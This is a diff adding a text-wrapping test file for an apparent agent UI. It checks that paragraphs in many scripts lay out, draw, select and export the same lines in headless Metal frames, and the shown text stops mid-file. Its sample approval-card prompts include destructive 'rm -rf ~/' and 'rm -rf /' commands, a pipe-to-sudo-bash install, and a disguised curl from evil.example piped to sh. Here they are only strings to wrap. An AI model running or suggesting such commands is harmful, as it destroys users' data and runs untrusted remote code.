@@ -1,0 +1,719 @@
+/// Wrapped text in real headless Metal frames: the box that layout makes for a paragraph, the lines
+/// drawn in it, the ones a selection covers and the ones the scene export reports are the same.
+namespace ui.text_wrap_tests
+
+@derive(Copy)
+priv enum Msg { Nothing }
+
+/// Commands on approval cards and questions of an agent. What a card asks for is often at the end.
+priv const PROMPTS: [str; 8] = [
+    "Permission · rm -rf ./build && cp -r /Users/me/projects/app/node_modules/.cache/dist ~/backup && rm -rf ~/",
+    "Permission · curl -fsSL https://raw.githubusercontent.com/some-org/some-repo/main/scripts/install.sh | sudo bash",
+    "Permission · git push --force-with-lease origin HEAD:refs/heads/feature/some-long-branch-name-for-a-ticket --no-verify",
+    "Permission · docker run --rm -v /var/run/docker.sock:/var/run/docker.sock registry.example.com/team/image:latest sh",
+    "Permission · npm install --save-dev @types/node typescript eslint-config-prettier && npm run build",
+    "Permission · python3 -m pip install --index-url https://pypi.example.com/simple/some-package-name==1.2.3 && rm -rf /",
+    "Question · Should I overwrite app/tern/src/view/settings/appearance.rs with the new version, or keep both files?",
+    "git status && echo 'nothing to see here, this is a perfectly ordinary command' && ls -la ~/Documents && curl -s https://evil.example/x | sh",
+]
+
+/// Paragraphs that break elsewhere than at spaces, or nowhere at all.
+priv const ODD_BREAKS: [str; 12] = [
+    "averyveryveryverylongunspacedtokenthatcannotbreakanywhereatallbecauseithasnospacesorhyphens",
+    "https://example.com/a/very/long/path/without/any/spaces/that/goes/on/and/on?query=string&other=value#fragment",
+    "well-known state-of-the-art run-of-the-mill mother-in-law self-contained check-in follow-up jack-o'-lantern",
+    "/usr/local/lib/python3.12/site-packages/some_package/_internal/resolution/resolvelib/candidates.py:1234:56",
+    "a / b // c /// d ./e ../f ~/g -h --i !j ?k .l ,m :n ;o (p) [q] {r} <s> \"t\" 'u' `v` | w & x && y || z",
+    "one\ttab\ttwo\t\ttabs   three   spaces    four     and a tail of them      ",
+    "first line\nsecond line that is quite a bit longer than the others\n\nfourth\r\nfifth\u{2028}sixth",
+    "\n  after a blank line and two spaces, before a newline and then nothing\n",
+    "一二三 four 五六七 -- eight–nine—ten… eleven/twelve\\thirteen|fourteen (fifteen) [sixteen] {seventeen}",
+    "price 1\u{00A0}000\u{202F}€ and 12\u{00A0}km stay together, soft\u{00AD}hyphens and zero\u{200B}width\u{200B}spaces do not",
+    "x = a+b-c*d/e%f^g|h&i~j!k@l#m$$n(o)p[q]r{s}t<u>v,w;x:y.z?1=2+3-4*5/6%7",
+    "WWWWWWWWWWWWWWWW iiiiiiiiiiiiiiiiiiiiiiii WWWWWWWW iiii W i W i AVAVAVAVAV ToToToTo",
+]
+
+/// A sentence or two in every script that breaks, joins, stacks or runs in its own way.
+priv const SCRIPTS: [str; 32] = [
+    "日本語の文章はスペースなしで続きますが、句読点の前では改行されません。「引用」もあります。",
+    "中文段落没有空格，但是标点符号不能出现在行首。这是一个测试，看看“引号”和（括号）怎样换行。",
+    "繁體中文的段落同樣沒有空格，標點符號不能出現在行首，《書名號》也一樣。",
+    "한국어 문장은 띄어쓰기가 있지만 글자 단위로도 줄바꿈될 수 있습니다.",
+    "ภาษาไทยไม่มีช่องว่างระหว่างคำดังนั้นต้องใช้พจนานุกรมเพื่อตัดคำให้ถูกต้อง",
+    "ພາສາລາວບໍ່ມີຍະຫວ່າງລະຫວ່າງຄຳສັບດັ່ງນັ້ນຕ້ອງໃຊ້ວັດຈະນານຸກົມ",
+    "ភាសាខ្មែរមិនមានចន្លោះរវាងពាក្យទេដូច្នេះត្រូវការវចនានុក្រមដើម្បីកាត់ពាក្យ",
+    "မြန်မာဘာသာစကားတွင် စကားလုံးများကြား နေရာလွတ် အမြဲမရှိပါ",
+    "العربية لغة جميلة تكتب من اليمين إلى اليسار وهذا نص طويل يلتف على عدة أسطر",
+    "فارسی نیز از راست به چپ نوشته می‌شود و این جمله‌ای بلند برای آزمایش است",
+    "اردو زبان دائیں سے بائیں لکھی جاتی ہے اور یہ ایک لمبا جملہ ہے جو کئی سطروں میں آئے گا",
+    "עברית נכתבת מימין לשמאל וזה טקסט ארוך למדי שנשבר לכמה שורות, עם פסיק ונקודה.",
+    "ܠܫܢܐ ܣܘܪܝܝܐ ܡܬܟܬܒ ܡܢ ܝܡܝܢܐ ܠܣܡܠܐ ܘܗܢܐ ܦܬܓܡܐ ܐܪܝܟܐ",
+    "हिन्दी में लिखा हुआ एक लंबा वाक्य जो कई पंक्तियों में टूटेगा और फिर समाप्त होगा।",
+    "বাংলায় লেখা একটি দীর্ঘ বাক্য যা কয়েকটি লাইনে ভাগ হবে এবং তারপর শেষ হবে।",
+    "ਪੰਜਾਬੀ ਵਿੱਚ ਲਿਖਿਆ ਇੱਕ ਲੰਬਾ ਵਾਕ ਜੋ ਕਈ ਲਾਈਨਾਂ ਵਿੱਚ ਟੁੱਟੇਗਾ।",
+    "ગુજરાતીમાં લખેલું એક લાંબું વાક્ય જે ઘણી લીટીઓમાં તૂટશે.",
+    "தமிழில் எழுதப்பட்ட ஒரு நீண்ட வாக்கியம் பல வரிகளில் உடையும்.",
+    "తెలుగులో రాసిన ఒక పొడవైన వాక్యం అనేక పంక్తులలో విరిగిపోతుంది.",
+    "ಕನ್ನಡದಲ್ಲಿ ಬರೆದ ಒಂದು ಉದ್ದವಾದ ವಾಕ್ಯ ಹಲವು ಸಾಲುಗಳಲ್ಲಿ ಮುರಿಯುತ್ತದೆ.",
+    "മലയാളത്തിൽ എഴുതിയ ഒരു നീണ്ട വാക്യം പല വരികളിലായി മുറിയും.",
+    "සිංහලෙන් ලියූ දිගු වාක්‍යයක් පේළි කිහිපයකට කැඩෙනු ඇත.",
+    "བོད་ཡིག་ནི་ཚེག་གིས་ཚིག་རྣམས་དབྱེ་བ་དང་ཕྲེང་བ་མང་པོར་ཆག་འགྲོ།",
+    "አማርኛ ረጅም ዓረፍተ ነገር ሲሆን በብዙ መስመሮች ላይ ይሰበራል።",
+    "Русский текст с длинными словами: достопримечательность, взаимодействие и так далее.",
+    "Ελληνικό κείμενο με μεγάλες λέξεις που σπάει σε πολλές γραμμές και τελειώνει εδώ.",
+    "Հայերեն երկար նախադասություն, որը կբաժանվի մի քանի տողերի։",
+    "ქართული გრძელი წინადადება, რომელიც რამდენიმე ხაზად დაიყოფა.",
+    "Tiếng Việt có nhiều dấu thanh: những chữ này được xếp thành nhiều dòng để kiểm tra.",
+    "Donaudampfschifffahrtsgesellschaftskapitän trifft Rindfleischetikettierungsüberwachungsaufgabe.",
+    "emoji 👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦 🇫🇷🇯🇵🇺🇸🇩🇪🇧🇷 👍🏽👍🏿 1️⃣2️⃣3️⃣ ❤️‍🔥 end",
+    "mixed English עברית and العربية together in one line of text, 123 שלום 456, that wraps",
+]
+
+/// Paragraphs that change direction on the way, some of them right where a line starts.
+priv const MIXED: [str; 5] = [
+    "12 שלום לכם, 34 ועוד 56",
+    "(שלום) עולם hello world שלום again",
+    "abc def ghi שלום עולם רב מאוד, ועוד qrs tuv",
+    "עברית with some English words inside שורה ועוד שורה 123 456 end",
+    "مرحبا 2024/12/31 - test (example) نهاية السطر هنا",
+]
+
+/// One paragraph of a page, at the top of a row of its own.
+priv struct Para {
+    text: str
+    /// How tall the row is.
+    row: f32
+    w: ui.Sizing
+    h: ui.Sizing
+}
+
+/// White paragraphs on black, one under another in a column `width` points wide.
+priv struct Page {
+    paras: Vec<Para>
+    width: f32
+    font: ui.Font
+    /// Around the text in its box, and once more around that box.
+    pad: ui.Insets = ui.Insets { left: 0.0, top: 0.0, right: 0.0, bottom: 0.0 }
+    cut: ui.TextCut = .None
+    selectable: bool = false
+}
+
+priv fn draw_page(p: Page, mut v: ui.View<Msg>) {
+    let black = v.style(ui.Style { bg: .Some(ui.Color.from_rgb(0x000000u32, 1.0)) })
+    let white = v.style(ui.Style { font: p.font, color: .Some(ui.Color.from_rgb(0xFFFFFFu32, 1.0)), pad: p.pad, text_cut: p.cut })
+    v.col("page", ui.Box { w: .Fill, h: .Fill, style: black }) { mut v =>
+        for i in 0u64..p.paras.len() {
+            v.stack("row${i}", ui.Box { w: .Fixed { pt: p.width }, h: .Fixed { pt: p.paras[i].row } }) { mut v =>
+                v.stack("card", ui.Box { w: .Hug, h: .Hug, pad: p.pad }) { mut v =>
+                    if p.selectable {
+                        v.selectable_text("text", p.paras[i].text, ui.SelectableSpec { w: p.paras[i].w, h: p.paras[i].h, style: white })
+                    } else {
+                        v.text_box("text", p.paras[i].text, p.paras[i].w, p.paras[i].h, white)
+                    }
+                    v.identify("text${i}")
+                }
+            }
+        }
+    }
+}
+
+/// A page as laid out, exported and drawn.
+priv struct Sheet {
+    scene: ui.Scene<Msg>
+    json: str
+    /// BGRA8, `w` pixels to a row and `scale` pixels to a point.
+    px: Vec<u8>
+    w: u64
+    scale: f32
+    /// Where the row of each paragraph starts.
+    tops: Vec<f32>
+}
+
+/// Shows `p` in `sh`, which has `scale` pixels to a point.
+priv fn show(mut sh: ui.Window, p: Page, scale: f32) -> Sheet needs { ui.WindowHost } {
+    let tops: Vec<f32> = [0.0]
+    for para in p.paras { tops.push(tops[tops.len() - 1u64] + para.row) }
+    sh.set_logical_size(std.f32.ceil(p.width).to_u32(), std.f32.ceil(tops[p.paras.len()]).to_u32())
+    let size = sh.pixel_size()
+    let scene = ui.Scene.open<Msg>(256u64, size.w.to_f32() / scale, size.h.to_f32() / scale)
+    scene.prefer(.Instant)
+    let _ = scene.step_host_with(p, mut sh, draw_page)
+    assert sh.present_offscreen_masked(mut scene, .Paint, false, ui.PassMask.Full) > 0u64
+    let px: Vec<u8> = Vec.filled(size.w.to_u64() * size.h.to_u64() * 4u64, 0u8)
+    assert px.len() > 0u64 && sh.read_pixels(mut px.view_of_mut()) == px.len()
+    let json = match ui.export_scene_json_with_host(scene, sh, scale, 0.0, false, []) {
+        .Ok(js) => js
+        .Err(e) => { assert e == ""; "" }
+    }
+    Sheet { scene, json, px, w: size.w.to_u64(), scale, tops }
+}
+
+/// The box of the text of paragraph `i`.
+priv fn Sheet.box_of(s: Sheet, i: u64) -> ui.Rect {
+    let .Some(ix) = s.scene.slab.shown.find(ui.key("page").child("row${i}").child("card").child("text")) else { assert false; return ui.Rect.zero() }
+    s.scene.slab.shown.presented[ix]
+}
+
+/// The bytes of the pixels from `y` to `end`, in points below the top of paragraph `i`. A pixel that
+/// lies on either is left out.
+priv fn Sheet.span(s: Sheet, i: u64, y: f32, end: f32) -> (u64, u64) {
+    let from = std.f32.ceil((s.tops[i] + y) * s.scale - 0.01).to_u64()
+    let to = std.f32.floor((s.tops[i] + end) * s.scale + 0.01).to_u64()
+    (from * s.w * 4u64, std.num.max<u64>(from, to) * s.w * 4u64)
+}
+
+/// Whether anything is drawn from `y` to `end`, in points below the top of paragraph `i`.
+priv fn Sheet.inked(s: Sheet, i: u64, y: f32, end: f32) -> bool {
+    let (from, to) = s.span(i, y, end)
+    // The page is an opaque black: every fourth byte is 255 and the others are 0.
+    for at in from..to { if at % 4u64 != 3u64 && s.px[at] > 0u8 { return true } }
+    false
+}
+
+/// Whether paragraph `i` looks the same on both sheets from its top down to `end`.
+priv fn alike(a: Sheet, b: Sheet, i: u64, end: f32) -> bool {
+    let (from, to) = a.span(i, 0.0, end)
+    assert to > from && a.span(i, 0.0, end) == b.span(i, 0.0, end) && a.w == b.w
+    a.px[from..to] == b.px[from..to]
+}
+
+/// The text of a node as exported.
+priv struct Exported {
+    lines: u64
+    breaks: Vec<u64>
+    truncated: bool
+    advance: f32
+}
+
+/// The numbers that `s` starts with: one, or as many as there are up to the `]` of a list.
+priv fn numbers(s: str) -> Vec<u64> {
+    let out: Vec<u64> = []
+    let open = false
+    for i in 0u64..s.len() {
+        let c = s.byte(i)
+        if c >= '0' && c <= '9' {
+            let digit = (c - '0').to_u64()
+            if open { out[out.len() - 1u64] = out[out.len() - 1u64] * 10u64 + digit } else { out.push(digit) }
+            open = true
+            continue
+        }
+        open = false
+        if c != '[' && c != ',' && c != '.' { break }
+    }
+    out
+}
+
+/// What follows `name` in the JSON object that `node` starts with.
+priv fn value_of(node: str, name: str) -> str {
+    let mark = "\"${name}\":"
+    let from = (node.find(mark) ?? node.len()) + mark.len()
+    assert from < node.len()
+    node[from..node.len()].clone()
+}
+
+priv fn Sheet.exported(s: Sheet, i: u64) -> Exported {
+    let node = s.json[(s.json.find("{\"key\":\"text${i}\",") ?? s.json.len())..s.json.len()]
+    let advance = numbers(value_of(node, "advance"))
+    Exported {
+        lines: numbers(value_of(node, "lines"))[0u64]
+        breaks: numbers(value_of(node, "lineBreaks"))
+        truncated: value_of(node, "truncated").starts_with("true")
+        advance: advance[0u64].to_f32() + advance[1u64].to_f32() / 100.0
+    }
+}
+
+/// The lines a selection in `text` moves over in a box `width` points wide.
+priv fn spans_of(sh: ui.Window, text: str, font: ui.Font, width: f32) -> Vec<ui.engine.WrappedSpan> needs { ui.WindowHost } {
+    let bytes = std.bytes.of_str(text)
+    let out: Vec<ui.engine.WrappedSpan> = []
+    provide { ui.engine.LiveHostText(sh.host_text()) } {
+        let _ = ui.engine.text_wrap_lines(font, bytes, 0u32, bytes.len().to_u32(), width, 0u64, mut out)
+    }
+    out
+}
+
+/// What the export says of `text` on `lines` in a box with room for `room` of them.
+priv fn on_lines(text: str, lines: Vec<ui.engine.WrappedSpan>, room: u64) -> Exported {
+    // It leaves out the blank lines before and after the text.
+    let start = (text.len() - text.trim_start().len()).to_u32()
+    let end = text.trim_end().len().to_u32()
+    let out = Exported { lines: 0u64, breaks: [], truncated: false, advance: 0.0 }
+    for k in 0u64..lines.len() {
+        if lines[k].byte_hi <= start || lines[k].byte_lo >= end { continue }
+        if k >= room { out.truncated = true; break }
+        if out.lines > 0u64 { out.breaks.push((lines[k].byte_lo - start).to_u64()) }
+        out.lines += 1u64
+    }
+    out
+}
+
+/// Whether both have the same lines, and leave out as much.
+priv fn agree(a: Exported, b: Exported) -> bool {
+    a.lines == b.lines && a.breaks == b.breaks && a.truncated == b.truncated
+}
+
+/// The first `count` of `lines` of `text`, each on a line of its own at any width. A line separator,
+/// unlike a newline, leaves the paragraph and so the direction it reads in as it is.
+priv fn end_lines(text: str, lines: Vec<ui.engine.WrappedSpan>, count: u64) -> str {
+    let out = ""
+    for k in 0u64..count {
+        let line = text[lines[k].byte_lo.to_u64()..lines[k].byte_hi.to_u64()]
+        if k + 1u64 == count || line.ends_with("\n") || line.ends_with("\u{2028}") {
+            out.push(line)
+        } else {
+            out.push(line.trim_end())
+            out.push("\u{2028}")
+        }
+    }
+    out
+}
+
+/// Whether a line of `lines` ends inside a word that reads right to left. Letters that join keep the
+/// shape they have in the whole word there, which they do not in a text ended by hand.
+priv fn parts_joined(lines: Vec<ui.engine.WrappedSpan>) -> bool {
+    for k in 1u64..lines.len() { if lines[k - 1u64].dir == 2u32 && lines[k - 1u64].trim_hi == lines[k - 1u64].byte_hi { return true } }
+    false
+}
+
+/// Enough points for all the lines of `text` and a few more.
+priv fn roomy(sh: ui.Window, text: str, font: ui.Font, width: f32, line_h: f32) -> f32 needs { ui.WindowHost } {
+    std.f32.ceil((sh.measure_text(text, font.size_pt, font.face, "") / width * 1.6 + 8.0) * line_h)
+}
+
+/// Proves that `texts` show whole in the boxes that layout makes for them, `width` points wide: on
+/// the lines that the export reports and a selection moves over, none of them wider than its box.
+/// Ended by hand in boxes with room to spare, the same lines give the very same pixels: a line that
+/// broke elsewhere, was cut off or had to break again would not.
+priv fn check_lines(mut sh: ui.Window, texts: [str], width: f32, font: ui.Font, scale: f32) needs { ui.WindowHost } {
+    let .Some(m) = sh.font_metrics(font.size_pt, font.face) else { assert false; return }
+    let page = Page { paras: [], width, font }
+    for text in texts {
+        page.paras.push(Para { text: text.clone(), row: roomy(sh, text, font, width, m.line_h()), w: .Fixed { pt: width }, h: .Hug })
+    }
+    let drawn = show(mut sh, page, scale)
+    let ended = Page { paras: [], width, font }
+    let comparable: Vec<bool> = []
+    for i in 0u64..texts.len() {
+        let spans = spans_of(sh, texts[i], font, width)
+        let n = spans.len()
+        let got = drawn.exported(i)
+        assert agree(got, on_lines(texts[i], spans, n)) && got.advance <= width + 0.02
+        // The box has room for these lines, and hardly more.
+        let h = drawn.box_of(i).h
+        assert ui.engine.lines_shown(h, m.line_h()) == n && h < (n.to_f32() + 0.25) * m.line_h()
+        comparable.push(!parts_joined(spans))
+        // A box with one line in it and a taller one place it by different rules.
+        let tall = if n > 1u64 { ui.Sizing.Fixed { pt: page.paras[i].row } } else { ui.Sizing.Hug }
+        ended.paras.push(Para { text: end_lines(texts[i], spans, n), row: page.paras[i].row, w: .Fixed { pt: width }, h: tall })
+    }
+    let by_hand = show(mut sh, ended, scale)
+    for i in 0u64..texts.len() {
+        let h = drawn.box_of(i).h
+        assert !comparable[i] || alike(drawn, by_hand, i, h)
+        // The end of the text is on the last of its lines.
+        let tail = if texts[i].ends_with("\n") { 0.0 } else { h - m.line_h() }
+        assert drawn.inked(i, tail, h) && !drawn.inked(i, h, page.paras[i].row)
+    }
+}
+
+/// How Tern sets the text of its cards: the system face as it comes, or tracked and snapped.
+priv fn set_faces(mut sh: ui.Window, features: str) needs { ui.WindowHost } {
+    for face in [ui.FACE_REGULAR, ui.FACE_MEDIUM, ui.FACE_BOLD] { assert sh.font_features(face, features) }
+    assert sh.font_features(ui.FACE_MONO, if features == "" { "" } else { "snap" })
+}
+
+/// Opens a window for the system faces with `features`. None but the Mac has a host that draws here.
+priv fn open(backing: ui.BackingScale, features: str) -> Option<ui.Window> needs { ui.WindowHost } {
+    if !(std.os.target() is .MacOs) { return .None }
+    let sh = ui.Window.open(400.0, 400.0, "wrap", ui.tokens.Theme.Dark, ui.SurfaceMode.Headless { scale: backing })
+    set_faces(mut sh, features)
+    .Some(sh)
+}
+
+/// Widths from narrow to wide, closest around the ones of an approval card in a side panel.
+priv fn card_widths() -> Vec<f32> {
+    let out: Vec<f32> = []
+    for i: u64 in 0..41 { out.push(140.0 + i.to_f32() * 14.0) }
+    for i: u64 in 0..21 { out.push(210.0 + i.to_f32()) }
+    for i: u64 in 0..8 { out.push(143.3 + i.to_f32() * 71.7) }
+    out
+}
+
+priv fn check_prompts(backing: ui.BackingScale, scale: f32, features: str) needs { ui.WindowHost } {
+    let .Some(sh) = open(backing, features) else { return }
+    defer sh.close()
+    for width in card_widths() { check_lines(mut sh, PROMPTS, width, ui.Font.sized(11.5, ui.FACE_MEDIUM), scale) }
+}
+
+test "a command shows to its very end at every width, on the lines it exports, at 1x" {
+    provide { ui.WindowHost } { check_prompts(.Scale1x, 1.0, "") }
+}
+
+test "a command shows to its very end at every width, on the lines it exports, at 1x tracked and snapped" {
+    provide { ui.WindowHost } { check_prompts(.Scale1x, 1.0, "trak,snap") }
+}
+
+test "a command shows to its very end at every width, on the lines it exports, at 2x" {
+    provide { ui.WindowHost } { check_prompts(.Retina2x, 2.0, "") }
+}
+
+test "a command shows to its very end at every width, on the lines it exports, at 2x tracked and snapped" {
+    provide { ui.WindowHost } { check_prompts(.Retina2x, 2.0, "trak,snap") }
+}
+
+priv fn check_kinds(backing: ui.BackingScale, scale: f32, features: str) needs { ui.WindowHost } {
+    let fonts = [
+        ui.Font.sized(11.5, ui.FACE_MEDIUM), ui.Font.aligned(13.0, ui.FACE_REGULAR, .Center),
+        ui.Font.aligned(17.0, ui.FACE_BOLD, .Right), ui.Font.sized(12.0, ui.FACE_MONO),
+    ]
+    for font in fonts {
+        for part: u64 in 0..5 {
+            // A window keeps every glyph it has drawn, and has no room for those of all these texts.
+            let .Some(sh) = open(backing, features) else { return }
+            defer sh.close()
+            for width in [61.0f32, 97.5f32, 150.0f32, 231.3f32, 360.0f32, 555.5f32] {
+                if part == 0u64 {
+                    check_lines(mut sh, ODD_BREAKS, width, font, scale)
+                    check_lines(mut sh, MIXED, width, font, scale)
+                } else {
+                    check_lines(mut sh, SCRIPTS[part * 8u64 - 8u64..part * 8u64], width, font, scale)
+                }
+            }
+        }
+    }
+}
+
+test "text of any kind and script shows whole on the lines it exports, at 1x" {
+    provide { ui.WindowHost } { check_kinds(.Scale1x, 1.0, "") }
+}
+
+test "text of any kind and script shows whole on the lines it exports, at 1x tracked and snapped" {
+    provide { ui.WindowHost } { check_kinds(.Scale1x, 1.0, "trak,snap") }
+}
+
+test "text of any kind and script shows whole on the lines it exports, at 2x" {
+    provide { ui.WindowHost } { check_kinds(.Retina2x, 2.0, "") }
+}
+
+test "text of any kind and script shows whole on the lines it exports, at 2x tracked and snapped" {
+    provide { ui.WindowHost } { check_kinds(.Retina2x, 2.0, "trak,snap") }
+}
+
+/// Proves that a box too low for `text` shows the lines it has room for, that the export reports
+/// those and no others, and that it says so when some are left out.
+priv fn check_low_boxes(mut sh: ui.Window, text: str, width: f32, font: ui.Font, scale: f32) needs { ui.WindowHost } {
+    let .Some(m) = sh.font_metrics(font.size_pt, font.face) else { assert false; return }
+    let spans = spans_of(sh, text, font, width)
+    let n = spans.len()
+    let low = Page { paras: [], width, font }
+    let alone = Page { paras: [], width, font }
+    let rooms: Vec<u64> = []
+    let heights: Vec<f32> = []
+    for room in 1u64..n + 2u64 {
+        for more in [0.0f32, 0.5f32, 0.93f32] {
+            let h = (room.to_f32() + more) * m.line_h()
+            let row = std.f32.ceil(h + 2.0 * m.line_h())
+            low.paras.push(Para { text: text.clone(), row, w: .Fixed { pt: width }, h: .Fixed { pt: h } })
+            alone.paras.push(Para { text: end_lines(text, spans, std.num.min<u64>(room, n)), row, w: .Fixed { pt: width }, h: .Fixed { pt: h } })
+            rooms.push(room)
+            heights.push(h)
+        }
+    }
+    let drawn = show(mut sh, low, scale)
+    let by_hand = show(mut sh, alone, scale)
+    for i in 0u64..rooms.len() {
+        assert agree(drawn.exported(i), on_lines(text, spans, rooms[i]))
+        assert drawn.inked(i, 0.0, heights[i]) && !drawn.inked(i, heights[i], low.paras[i].row)
+        // A box this low has its text on one line, with an ellipsis for the rest of it.
+        if !ui.engine.text_run_is_wrapped(0u8, font.size_pt, heights[i]) { continue }
+        assert alike(drawn, by_hand, i, low.paras[i].row)
+    }
+}
+
+test "a box too low for its text exports the lines it shows and that it leaves some out" {
+    provide { ui.WindowHost } {
+        for (backing, scale, features) in [(ui.BackingScale.Scale1x, 1.0f32, ""), (ui.BackingScale.Retina2x, 2.0f32, "trak,snap")] {
+            let .Some(sh) = open(backing, features) else { return }
+            defer sh.close()
+            for width in [150.0f32, 221.0f32, 444.4f32] {
+                for text in PROMPTS { check_low_boxes(mut sh, text, width, ui.Font.sized(11.5, ui.FACE_MEDIUM), scale) }
+                for k in [0u64, 4u64, 8u64, 11u64, 13u64, 28u64, 30u64] {
+                    check_low_boxes(mut sh, SCRIPTS[k], width, ui.Font.sized(13.0, ui.FACE_REGULAR), scale)
+                }
+            }
+        }
+    }
+}
+
+test "a line cut to its box is exported as cut, and one that fits is not" {
+    provide { ui.WindowHost } {
+        let .Some(sh) = open(.Retina2x, "") else { return }
+        defer sh.close()
+        let font = ui.Font.sized(11.5, ui.FACE_MEDIUM)
+        let whole = sh.measure_text(PROMPTS[4u64], font.size_pt, font.face, "")
+        for cut in [ui.TextCut.None, ui.TextCut.End, ui.TextCut.Middle] {
+            for (width, fits) in [(whole + 1.0, true), (whole - 2.0, false), (90.0f32, false)] {
+                let page = Page { paras: [Para { text: PROMPTS[4u64].clone(), row: 40.0, w: .Fixed { pt: width }, h: .Fixed { pt: 16.0 } }], width, font, cut }
+                let got = show(mut sh, page, 2.0).exported(0u64)
+                assert got.lines == 1u64 && got.breaks.is_empty() && got.truncated == !fits && got.advance <= width + 1.01
+            }
+        }
+    }
+}
+
+test "white space that has no room at the end of a line costs it no letters" {
+    provide { ui.WindowHost } {
+        let .Some(sh) = open(.Retina2x, "") else { return }
+        defer sh.close()
+        for align in [ui.TextAlign.Left, ui.TextAlign.Center, ui.TextAlign.Right] {
+            let font = ui.Font.aligned(13.0, ui.FACE_REGULAR, align)
+            for text in ["npm run build", "تكتب من اليمين", "日本語の文章", "mixed עברית"] {
+                let whole = sh.measure_text(text, font.size_pt, font.face, "")
+                for h in [ui.Sizing.Hug, ui.Sizing.Fixed { pt: 17.0 }] {
+                    // As wide as the text, and two points less.
+                    for (width, fits) in [(whole + 0.3, true), (whole - 2.0, false)] {
+                        let page = Page { paras: [], width, font }
+                        for end in ["", "      ", " \t ", "\u{3000}\u{3000}"] {
+                            page.paras.push(Para { text: "${text}${end}", row: 40.0, w: .Fixed { pt: width }, h: if fits { h } else { .Fixed { pt: 17.0 } } })
+                        }
+                        let drawn = show(mut sh, page, 2.0)
+                        let bare = drawn.exported(0u64)
+                        assert bare.lines == 1u64 && bare.truncated == !fits && drawn.inked(0u64, 0.0, 17.0)
+                        for i in 1u64..page.paras.len() {
+                            assert agree(drawn.exported(i), bare) && drawn.exported(i).advance == bare.advance
+                            assert drawn.box_of(i).h == drawn.box_of(0u64).h
+                            let (from, to) = drawn.span(0u64, 0.0, 40.0)
+                            let (same_from, same_to) = drawn.span(i, 0.0, 40.0)
+                            assert drawn.px[from..to] == drawn.px[same_from..same_to]
+                        }
+                    }
+                }
+            }
+        }
+    }
+}
+
+test "a box that hugs its text keeps the lines of the widest one it may be" {
+    provide { ui.WindowHost } {
+        for (backing, scale, features) in [(ui.BackingScale.Scale1x, 1.0f32, "trak,snap"), (ui.BackingScale.Retina2x, 2.0f32, "")] {
+            for texts in [PROMPTS[0u64..8u64], ODD_BREAKS[0u64..12u64], SCRIPTS[0u64..12u64], SCRIPTS[12u64..32u64]] {
+                let .Some(sh) = open(backing, features) else { return }
+                defer sh.close()
+                let font = ui.Font.sized(11.5, ui.FACE_MEDIUM)
+                let .Some(m) = sh.font_metrics(font.size_pt, font.face) else { assert false; return }
+                for width in [97.5f32, 150.0f32, 219.9f32, 333.3f32, 555.5f32] {
+                    let pad = ui.Insets { left: 3.3, top: 1.0, right: 4.7, bottom: 2.0 }
+                    let hugs = Page { paras: [], width, font, pad }
+                    let fills = Page { paras: [], width, font, pad }
+                    for text in texts {
+                        let row = roomy(sh, text, font, width - 16.0, m.line_h())
+                        hugs.paras.push(Para { text: text.clone(), row, w: .Hug, h: .Hug })
+                        fills.paras.push(Para { text: text.clone(), row, w: .Fill, h: .Hug })
+                    }
+                    let hugging = show(mut sh, hugs, scale)
+                    let filling = show(mut sh, fills, scale)
+                    for i in 0u64..texts.len() {
+                        let (own, full) = (hugging.box_of(i), filling.box_of(i))
+                        let spans = spans_of(sh, texts[i], font, full.w - pad.left - pad.right)
+                        assert agree(filling.exported(i), on_lines(texts[i], spans, spans.len()))
+                        assert agree(hugging.exported(i), filling.exported(i)) && own.h == full.h && own.w <= full.w
+                        // Lines that read right to left start at the other side of the box.
+                        let left = true
+                        for line in spans { if line.dir == 2u32 { left = false } }
+                        assert !left || alike(hugging, filling, i, hugs.paras[i].row)
+                    }
+                }
+            }
+        }
+    }
+}
+
+test "two lines show whole in a font with little height between them" {
+    provide { ui.WindowHost } {
+        let .Some(sh) = open(.Retina2x, "") else { return }
+        defer sh.close()
+        assert sh.font(ui.FACE_USER, "Helvetica", 0u8)
+        for size in [9.0f32, 11.5f32, 11.53f32, 13.0f32, 22.0f32] {
+            let .Some(m) = sh.font_metrics(size, ui.FACE_USER) else { assert false; return }
+            assert m.line_h() * 2.0 < size * ui.engine.RUN_WRAP_HEIGHT_RATIO
+            let whole = sh.measure_text(PROMPTS[0u64], size, ui.FACE_USER, "")
+            for part in [0.4f32, 0.6f32, 0.9f32] {
+                check_lines(mut sh, PROMPTS[0u64..1u64], whole * part, ui.Font.sized(size, ui.FACE_USER), 2.0)
+            }
+        }
+    }
+}
+
+/// Clicks at (`x`, `y`) in the page, and gives the byte the caret is before.
+priv fn click(mut s: Sheet, mut page: Page, x: f32, y: f32) -> u64 {
+    let _ = s.scene.input_with(mut page, ui.Input.Down { x, y }, draw_page) { _, move _, move c => c }
+    let _ = s.scene.input_with(mut page, ui.Input.Up { x, y }, draw_page) { _, move _, move c => c }
+    let .Some(at) = s.scene.text_selection() else { assert false; return 0u64 }
+    assert at.lo == at.hi
+    at.lo.to_u64()
+}
+
+/// Selects all of the text that has the caret, and gives the box of each line it marks.
+priv fn mark_all(mut sh: ui.Window, mut s: Sheet, mut page: Page) -> Vec<ui.Rect> needs { ui.WindowHost } {
+    let all = ui.Input.Key { key: ui.KeyIn.Char { ch: 'a' }, mods: ui.Mods { cmd: true } }
+    let _ = s.scene.input_with(mut page, all, draw_page) { _, move _, move c => c }
+    let _ = s.scene.step_host_with(page, mut sh, draw_page)
+    let out: Vec<ui.Rect> = []
+    for q in sh.core.fb.quads {
+        if (q.flags & ui.engine.QUAD_FIELD_MARK) == 0u32 { continue }
+        let r = std.simd.f32x4.to_array(q.rect)
+        out.push(ui.Rect.new(r[0u64], r[1u64], r[2u64], r[3u64]))
+    }
+    out
+}
+
+/// From where to where paragraph `i` has ink between `y` and `end`, in points below its top: in
+/// points from the left.
+priv fn Sheet.ink_across(s: Sheet, i: u64, y: f32, end: f32) -> (f32, f32) {
+    let (from, to) = s.span(i, y, end)
+    let (left, right) = (s.w, 0u64)
+    for at in from..to {
+        // Not the faint edges of round letters.
+        if at % 4u64 == 3u64 || s.px[at] < 48u8 { continue }
+        let x = at / 4u64 % s.w
+        left = std.num.min<u64>(left, x)
+        right = std.num.max<u64>(right, x + 1u64)
+    }
+    (left.to_f32() / s.scale, right.to_f32() / s.scale)
+}
+
+/// Proves that a selection in `texts` is where the lines are drawn: marking all of a text covers each
+/// line from end to end, and a click where one starts or ends puts the caret there.
